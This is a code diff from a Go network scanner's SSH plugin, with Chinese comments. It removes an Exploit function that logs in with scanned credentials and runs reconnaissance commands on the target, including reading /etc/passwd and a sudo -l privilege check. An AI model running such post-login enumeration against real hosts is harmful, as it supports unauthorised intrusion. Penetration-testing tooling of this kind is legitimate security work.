@@ -106,66 +106,6 @@ func (p *SSHPlugin) Scan(ctx context.Context, info *common.HostInfo) *ScanResult
 	}
 }
 
-// Exploit 执行SSH利用操作 - 实现真正的利用功能
-func (p *SSHPlugin) Exploit(ctx context.Context, info *common.HostInfo, creds Credential) *ExploitResult {
-	// 建立SSH连接
-	client := p.testCredential(ctx, info, creds)
-	if client == nil {
-		return &ExploitResult{
-			Success: false,
-			Error:   fmt.Errorf("SSH连接失败"),
-		}
-	}
-	defer client.Close()
-
-	target := fmt.Sprintf("%s:%s", info.Host, info.Ports)
-	common.LogSuccess(fmt.Sprintf("SSH利用开始: %s (用户: %s)", target, creds.Username))
-
-	// 执行系统信息收集命令
-	commands := []string{
-		"whoami",           // 当前用户
-		"uname -a",         // 系统信息
-		"id",               // 用户权限
-		"pwd",              // 当前目录
-		"ls -la /home",     // 用户目录
-		"cat /etc/passwd | head -10", // 系统用户（前10行）
-	}
-
-	var output strings.Builder
-	output.WriteString(fmt.Sprintf("=== SSH利用结果 - %s ===\n", target))
-
-	for _, cmd := range commands {
-		// 检查Context是否被取消
-		select {
-		case <-ctx.Done():
-			return &ExploitResult{
-				Success: false,
-				Output:  output.String(),
-				Error:   ctx.Err(),
-			}
-		default:
-		}
-
-		// 执行命令
-		result, err := p.executeCommand(client, cmd)
-		if err != nil {
-			output.WriteString(fmt.Sprintf("\n[ERROR] %s: %v\n", cmd, err))
-		} else {
-			output.WriteString(fmt.Sprintf("\n[CMD] %s\n%s\n", cmd, result))
-		}
-	}
-
-	// 尝试权限提升检测
-	sudoCheck, _ := p.executeCommand(client, "sudo -l 2>/dev/null || echo 'sudo not available'")
-	output.WriteString(fmt.Sprintf("\n[SUDO] 权限检查:\n%s\n", sudoCheck))
-
-	common.LogSuccess(fmt.Sprintf("SSH利用完成: %s", target))
-
-	return &ExploitResult{
-		Success: true,
-		Output:  output.String(),
-	}
-}
 
 // scanWithKey 使用SSH私钥扫描
 func (p *SSHPlugin) scanWithKey(ctx context.Context, info *common.HostInfo) *ScanResult {
